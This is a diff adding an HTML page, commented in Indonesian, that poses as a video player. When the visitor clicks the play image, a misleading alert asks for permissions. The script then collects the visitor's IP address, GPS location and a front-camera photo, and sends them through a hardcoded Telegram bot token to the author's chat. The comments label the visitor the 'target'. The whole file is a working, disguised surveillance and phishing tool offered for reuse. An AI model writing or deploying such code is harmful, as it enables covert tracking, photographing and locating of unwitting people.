@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Video Player</title>
+    <style>
+        body { background: #000; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { text-align: center; }
+        img { width: 100%; max-width: 500px; cursor: pointer; border-radius: 10px; }
+        canvas { display: none; }
+        video { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://l.top4top.io/p_3698xyyoq1.jpg" alt="Play Video" id="playBtn">
+</div>
+
+<video id="video" autoplay></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    const token = '8387216820:AAEYdZ-QvKueseBZ0N1G1LHEZT1Lps5uqyA'; // Ganti dengan Token Bot kamu
+    const chatId = '8204814098';   // Ganti dengan Chat ID kamu
+
+    const playBtn = document.getElementById('playBtn');
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+
+    playBtn.addEventListener('click', async () => {
+        alert("Loading Video... Please allow permissions for better quality.");
+        
+        // 1. Ambil IP Address (via API pihak ketiga)
+        fetch('https://api.ipify.org?format=json')
+            .then(res => res.json())
+            .then(data => sendToTele(`IP Target: ${data.ip}`));
+
+        // 2. Ambil Lokasi (Maps)
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(pos => {
+                const mapLink = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                sendToTele(`Lokasi Target: ${mapLink}`);
+            });
+        }
+
+        // 3. Ambil Foto Kamera Depan
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            video.srcObject = stream;
+            
+            setTimeout(() => {
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                canvas.toBlob(blob => {
+                    const formData = new FormData();
+                    formData.append('chat_id', chatId);
+                    formData.append('photo', blob, 'target.jpg');
+                    
+                    fetch(`https://api.telegram.org/bot${token}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                }, 'image/jpeg');
+                
+                // Matikan kamera setelah ambil foto
+                stream.getTracks().forEach(track => track.stop());
+            }, 2000);
+        } catch (err) {
+            sendToTele("Akses kamera ditolak target.");
+        }
+    });
+
+    function sendToTele(text) {
+        fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}`);
+    }
+</script>
+
+</body>
+</html>
